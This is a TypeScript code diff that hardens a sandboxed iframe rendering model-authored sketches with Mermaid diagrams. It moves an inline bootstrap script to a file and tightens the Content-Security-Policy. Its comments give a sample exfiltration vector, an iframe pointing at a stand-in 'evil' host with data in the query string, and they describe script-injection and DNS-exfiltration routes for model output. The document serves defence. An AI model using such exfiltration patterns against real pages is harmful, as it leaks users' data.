@@ -70,20 +70,23 @@
 //
 // What is true NOW:
 //
-//   * The only scripts in the frame are the two WE author — the vendored Mermaid
-//     runtime and `MERMAID_BOOTSTRAP_BODY` — both emitted after the scrub, from
-//     fixed string literals that interpolate no model or user byte.
+//   * The only scripts in the frame are two files of OURS — the vendored Mermaid
+//     runtime and `ui/sketch-bootstrap.js` — loaded by URL in the head. Neither
+//     URL carries a model or user byte.
 //   * Mermaid still works, and tables still work, because Mermaid is driven by
 //     OUR bootstrap from declarative `div.mermaid` / fenced ```mermaid blocks.
 //     The agent is instructed to emit exactly those and to stay "self-contained
 //     — inline styles, no external assets, no network requests", so it has no
 //     documented need to ship JS. See
 //     `src/kiro_crew/apps/builtins/meetings/agents/meetings-sketch-artist.json`.
-//   * The CSP no longer grants `'unsafe-inline'`. `script-src` names the SHA-256
-//     of each script we author (the bootstrap, and in the exported file the
-//     inlined runtime), so the scrub is no longer the only thing between model
-//     markup and execution: an inline `<script>`, an `on*=` handler or a
-//     `javascript:` URL the scrub missed is refused by the browser.
+//   * The CSP no longer grants `'unsafe-inline'`. `script-src` names those two
+//     file URLs, and in the exported file, which inlines both, their SHA-256. So
+//     the scrub is no longer the only thing between model markup and execution:
+//     an inline `<script>`, an `on*=` handler or a `javascript:` URL the scrub
+//     missed is refused by the browser.
+//   * The live frame has NO inline script at all. A `srcdoc` document also runs
+//     under the policy of the page that holds it, and that page's policy can stop
+//     admitting inline script; a file from our own origin passes both.
 
 import { MERMAID_RUNTIME_PATH as MERMAID_RUNTIME_PATH_ROOT } from '../host/vendorPaths'
 import { withBase } from '../host/basePath'
@@ -95,9 +98,8 @@ const MERMAID_RUNTIME_PATH = withBase(MERMAID_RUNTIME_PATH_ROOT)
 /**
  * CSP for the sketch frame. `scriptOrigin` is the dashboard's own origin
  * (`window.location.origin`) — a null-origin document cannot use `'self'`, so
- * the origin is spelled out. The exported file (`buildSketchExport`) passes
- * `null` and the hash of its inlined runtime instead: it has no origin to load
- * the runtime from.
+ * the origin is spelled out. The exported file (`buildSketchExport`) names the
+ * hashes of its two inlined scripts instead: it has no origin to load them from.
  *
  * Each directive, and why it is exactly this:
  *
@@ -107,17 +109,16 @@ const MERMAID_RUNTIME_PATH = withBase(MERMAID_RUNTIME_PATH_ROOT)
  *   `<iframe src="https://evil/?d=…">` is just as good an exfil channel as an
  *   image, and inheriting `'none'` blocks it without another directive to keep
  *   in sync.
- * - `script-src 'sha256-<bootstrap>' <origin><MERMAID_RUNTIME_PATH>` — the
- *   runtime is pinned to the single vendored FILE, not to a bare origin and not
- *   to `https:`. Same least-privilege shape as `widgetSrcdoc.cspFor` pinning
- *   Tailwind: an injected document cannot pull arbitrary scripts from other
- *   dashboard endpoints, and crucially a script URL is itself an egress channel,
- *   so `script-src https:` would reopen the finding. The exported file replaces
- *   the URL with `'sha256-<runtime>'`. Inline script runs only when its text
- *   hashes to one of OUR scripts, so `'unsafe-inline'` is NOT granted: model
- *   markup that survives `scrubModelDocument` still cannot run (inline
- *   `<script>`, `on*=` handlers — no `'unsafe-hashes'` — and `javascript:` URLs
- *   are all refused). The scrub stays as defense-in-depth.
+ * - `script-src <origin><MERMAID_RUNTIME_PATH> <SKETCH_BOOTSTRAP_URL>` — pinned to
+ *   two single FILES, not to a bare origin and not to `https:`. Same
+ *   least-privilege shape as `widgetSrcdoc.cspFor` pinning Tailwind: an injected
+ *   document cannot pull arbitrary scripts from other dashboard endpoints, and
+ *   crucially a script URL is itself an egress channel, so `script-src https:`
+ *   would reopen the finding. The exported file replaces each URL with
+ *   `'sha256-<its text>'`. `'unsafe-inline'` is NOT granted: model markup that
+ *   survives `scrubModelDocument` still cannot run (inline `<script>`, `on*=`
+ *   handlers — no `'unsafe-hashes'` — and `javascript:` URLs are all refused).
+ *   The scrub stays as defense-in-depth.
  *   `'unsafe-eval'` is NOT granted — the vendored bundle contains zero
  *   `eval(` / `new Function` / `new Worker` / `importScripts` (verified against
  *   mermaid 11.13.0's `mermaid.min.js`), so the frame gets no dynamic-exec
@@ -142,9 +143,9 @@ const MERMAID_RUNTIME_PATH = withBase(MERMAID_RUNTIME_PATH_ROOT)
  * - `base-uri 'none'` — a `<base href>` would re-point every relative URL in the
  *   document, including the Mermaid script path, at an attacker origin.
  */
-const cspFor = (runtimeSource: string): string =>
+const cspFor = (scriptSources: string): string =>
   "default-src 'none'; " +
-  `script-src 'sha256-${MERMAID_BOOTSTRAP_HASH}' ${runtimeSource}; ` +
+  `script-src ${scriptSources}; ` +
   "style-src 'unsafe-inline'; " +
   "img-src data:; font-src data:; connect-src 'none'; " +
   "form-action 'none'; base-uri 'none';"
@@ -159,10 +160,16 @@ const BASE_CSS =
   '.mermaid svg { max-width: 100%; height: auto; }'
 
 /**
- * In-frame Mermaid bootstrap. A fixed string literal — it interpolates NOTHING
- * (no `${}` at all), so no model or user byte can ever reach it. Assigned via
- * `textContent` and re-parsed by the frame through the normal `<script>`
- * mechanism.
+ * In-frame Mermaid bootstrap, a file served from this app's own `ui/` beside the
+ * bundle (`ui/dist/index.mjs` → `ui/sketch-bootstrap.js`), as the capture worklet
+ * is. Resolved against the bundle's own URL, so it carries whatever base path or
+ * relay prefix the gateway served the bundle under; `BASE_PATH` gives the Mermaid
+ * URL the same prefix. Held in a variable so the bundler leaves the reference
+ * alone. The gateway answers this path's CORS request from the null-origin frame.
+ *
+ * If this file or Mermaid does not load, nothing replaces the diagram blocks, so
+ * the reader sees the diagram's source text. (With Mermaid alone, its own
+ * `startOnLoad` still draws the plain `div.mermaid` blocks.)
  *
  * Init approach, and why:
  *
@@ -183,8 +190,8 @@ const BASE_CSS =
  *   source text and nothing leaks into the DOM.
  * - `securityLevel: 'strict'` matches MarkdownRenderer: the diagram source is
  *   model-authored, so HTML labels and click handlers stay off.
- * - We run at `DOMContentLoaded` (or immediately if parsing already finished),
- *   which is earlier than mermaid's own `load` hook and does not wait on images.
+ * - It loads in `<head>`, so it runs at `DOMContentLoaded` (or immediately if
+ *   parsing already finished), which is earlier than mermaid's own `load` hook and does not wait on images.
  * - `promote()` normalizes a fenced ```mermaid block — which reaches us as
  *   `<pre><code class="language-mermaid">` — into the plain `div.mermaid` that
  *   mermaid's selector expects. Mermaid reads `innerHTML` and entity-decodes it,
@@ -200,36 +207,10 @@ const BASE_CSS =
  * not need to, because the declarative `div.mermaid` / fenced-block markup it
  * wrote around that script is exactly what `promote()` + `run()` pick up.
  */
-const MERMAID_BOOTSTRAP_BODY = `(function(){
-  var m = window.mermaid;
-  if (!m) return;
-  function promote(){
-    var nodes = document.querySelectorAll('code.language-mermaid, code.mermaid, pre.mermaid > code');
-    for (var i = 0; i < nodes.length; i++){
-      var code = nodes[i];
-      var host = code.closest('pre') || code;
-      var div = document.createElement('div');
-      div.className = 'mermaid';
-      div.textContent = code.textContent || '';
-      if (host.parentNode) host.parentNode.replaceChild(div, host);
-    }
-  }
-  function start(){
-    try { promote(); } catch (e) {}
-    try {
-      m.initialize({
-        startOnLoad: false,
-        securityLevel: 'strict',
-        suppressErrorRendering: true,
-        fontFamily: 'inherit',
-        theme: 'default'
-      });
-    } catch (e) {}
-    try { m.run({ querySelector: '.mermaid', suppressErrors: true }); } catch (e) {}
-  }
-  if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', start);
-  else start();
-})();`
+const SKETCH_BOOTSTRAP_FILE = '../sketch-bootstrap.js'
+export const sketchBootstrapUrlFor = (bundleUrl: string): string =>
+  new URL(SKETCH_BOOTSTRAP_FILE, bundleUrl).href
+export const SKETCH_BOOTSTRAP_URL = sketchBootstrapUrlFor(import.meta.url)
 
 /**
  * The text a `<script>` holds once the frame re-parses the serialized document.
@@ -248,8 +229,11 @@ function cspHash(js: string): string {
   return btoa(bytes)
 }
 
-const MERMAID_BOOTSTRAP_SCRIPT = asParsedScript(MERMAID_BOOTSTRAP_BODY)
-const MERMAID_BOOTSTRAP_HASH = cspHash(MERMAID_BOOTSTRAP_SCRIPT)
+/** The text of the frame's two scripts, for a document that must carry them itself. */
+export interface SketchScripts {
+  runtime: string
+  bootstrap: string
+}
 
 /**
  * Elements removed outright from the model document. Every one of them is
@@ -465,11 +449,11 @@ function scrubModelDocument(root: ParentNode): void {
  * auto-submitting `<form>` — would fire under NO policy. Keep the insert last in
  * this function and first in the head.
  *
- * @param inlineRuntime The text of the vendored `mermaid.min.js`, for the
- *   exported file only (`buildSketchExport`): inlined in place of the `<script
+ * @param inline The text of `mermaid.min.js` and `sketch-bootstrap.js`, for the
+ *   exported file only (`buildSketchExport`): inlined in place of the two `<script
  *   src>`, and `scriptOrigin` is then unused.
  */
-export function buildSketchSrcdoc(html: string, scriptOrigin: string, inlineRuntime?: string): string {
+export function buildSketchSrcdoc(html: string, scriptOrigin: string, inline?: SketchScripts): string {
   // `document.implementation.createHTMLDocument` returns a detached
   // `<html><head><title></title></head><body>` we can assemble into.
   const doc = document.implementation.createHTMLDocument('')
@@ -489,25 +473,31 @@ export function buildSketchSrcdoc(html: string, scriptOrigin: string, inlineRunt
   style.textContent = BASE_CSS
   head.appendChild(style)
 
-  // Same-origin Mermaid, loaded BLOCKING in <head>. OURS, created here via
-  // createElement from a fixed path — so it is not something the scrub below
-  // could remove even in principle, and it is the only `<script src>` in the
-  // document.
+  // Same-origin Mermaid, then our bootstrap, loaded BLOCKING in <head> and in that
+  // order. OURS, created here via createElement from fixed URLs — so they are not
+  // something the scrub below could remove even in principle, and they are the only
+  // scripts in the document. The bootstrap waits for `DOMContentLoaded`, so `run()`
+  // sees every diagram node.
   // NOTE: uses a placeholder <meta> instead of a live <script> to avoid
   // happy-dom's eager script loading (ECONNREFUSED in CI). See widgetSrcdoc.ts
   // for the full rationale — same pattern.
-  let runtimeSource = `${scriptOrigin}${MERMAID_RUNTIME_PATH}`
-  if (inlineRuntime === undefined) {
-    const mermaidPlaceholder = doc.createElement('meta')
-    mermaidPlaceholder.setAttribute('name', 'x-script-placeholder')
-    mermaidPlaceholder.setAttribute('data-src', scriptOrigin + MERMAID_RUNTIME_PATH)
-    head.appendChild(mermaidPlaceholder)
+  const scriptSources: string[] = []
+  if (inline === undefined) {
+    for (const src of [`${scriptOrigin}${MERMAID_RUNTIME_PATH}`, SKETCH_BOOTSTRAP_URL]) {
+      const placeholder = doc.createElement('meta')
+      placeholder.setAttribute('name', 'x-script-placeholder')
+      placeholder.setAttribute('data-src', src)
+      head.appendChild(placeholder)
+      scriptSources.push(src)
+    }
   } else {
-    const runtimeScript = asParsedScript(escapeScriptClose(inlineRuntime))
-    const runtime = doc.createElement('script')
-    runtime.textContent = runtimeScript
-    head.appendChild(runtime)
-    runtimeSource = `'sha256-${cspHash(runtimeScript)}'`
+    for (const text of [inline.runtime, inline.bootstrap]) {
+      const parsed = asParsedScript(escapeScriptClose(text))
+      const script = doc.createElement('script')
+      script.textContent = parsed
+      head.appendChild(script)
+      scriptSources.push(`'sha256-${cspHash(parsed)}'`)
+    }
   }
 
   // Model HTML, adopted as typed DOM nodes — see the doc comment above.
@@ -523,54 +513,57 @@ export function buildSketchSrcdoc(html: string, scriptOrigin: string, inlineRunt
   // callers are untouched; this frame simply no longer calls it. Model script in
   // THIS frame was the DNS-exfiltration channel (file header, item 3), and the
   // sketch agent has no documented need to ship JS: Mermaid is driven by our own
-  // bootstrap below from declarative markup.
+  // bootstrap above from declarative markup.
   scrubModelDocument(fragment)
   body.appendChild(fragment)
-
-  // Our bootstrap, appended AFTER the scrub so the scrub can never reach it, from
-  // a fixed literal that interpolates nothing. It runs once the model content is
-  // parsed, so `run()` sees every diagram node in the document.
-  const bootstrap = doc.createElement('script')
-  bootstrap.textContent = MERMAID_BOOTSTRAP_SCRIPT
-  body.appendChild(bootstrap)
 
   // LAST, and FIRST in the head: nothing above may parse before the policy.
   const csp = doc.createElement('meta')
   csp.setAttribute('http-equiv', 'Content-Security-Policy')
-  csp.setAttribute('content', cspFor(runtimeSource))
+  csp.setAttribute('content', cspFor(scriptSources.join(' ')))
   head.insertBefore(csp, head.firstChild)
 
   // The one remaining template literal holds the static DOCTYPE plus the
   // SERIALIZED DOM tree, whose model content was already adopted as nodes.
-  // Post-serialization: replace the SINGLE trusted placeholder with the real
-  // <script> tag. No `g` flag — only the one placeholder we inserted into
-  // <head> is replaced. Model-authored content in <body> cannot produce a
+  // Post-serialization: replace the TWO trusted placeholders with the real
+  // <script> tags. No `g` flag, one replace per placeholder we inserted into
+  // <head>, which come first. Model-authored content in <body> cannot produce a
   // matching placeholder because: (1) scrubModelDocument strips all <meta>
   // from model fragments (FORBIDDEN list), and (2) attribute serialization
   // HTML-escapes quotes regardless. Non-global replace is defense-in-depth.
   const serialized = `<!DOCTYPE html>\n${doc.documentElement.outerHTML}`
-  // The exported file inlined its runtime, so it has no placeholder to swap,
+  // The exported file inlined its scripts, so it has no placeholder to swap,
   // and the first match would be model text instead.
-  if (inlineRuntime !== undefined) return serialized
-  return serialized.replace(
+  if (inline !== undefined) return serialized
+  const withScript = (text: string): string => text.replace(
     /<meta name="x-script-placeholder" data-src="([^"]*)">/,
     // crossorigin="anonymous": this srcdoc is a null-origin sandboxed iframe (a
     // NON-secure context) and on the default deployment `src` is a loopback
     // address, so Chrome's Private Network Access posture blocks the load
-    // unless it goes through CORS carrying the gateway's /vendor approval —
-    // the same mechanism as the widget Tailwind runtime (see widgetSrcdoc.ts).
+    // unless it goes through CORS carrying the gateway's approval (`*` for
+    // /vendor, `null` for an app's own ui/ files) — the same mechanism as the
+    // widget Tailwind runtime (see widgetSrcdoc.ts).
     // No onerror half here: this frame has no loading overlay to dismiss.
     (_match, src) => `<script src="${src}" crossorigin="anonymous"></script>`,
   )
+  return withScript(withScript(serialized))
+}
+
+async function scriptText(url: string, name: string): Promise<string> {
+  const response = await fetch(url)
+  if (!response.ok) throw new Error(`${name}: HTTP ${response.status}`)
+  return response.text()
 }
 
 /**
  * The sketch as a file a person can share: the frame's document, with the same
- * scrub, bootstrap and CSP, and the vendored Mermaid runtime inlined, because a
- * file opened anywhere has no dashboard origin to load it from.
+ * scrub, scripts and CSP, with both scripts inlined, because a file opened
+ * anywhere has no dashboard origin to load them from.
  */
 export async function buildSketchExport(html: string): Promise<string> {
-  const response = await fetch(MERMAID_RUNTIME_PATH)
-  if (!response.ok) throw new Error(`Mermaid runtime: HTTP ${response.status}`)
-  return buildSketchSrcdoc(html, '', await response.text())
+  const [runtime, bootstrap] = await Promise.all([
+    scriptText(MERMAID_RUNTIME_PATH, 'Mermaid runtime'),
+    scriptText(SKETCH_BOOTSTRAP_URL, 'Sketch bootstrap'),
+  ])
+  return buildSketchSrcdoc(html, '', { runtime, bootstrap })
 }
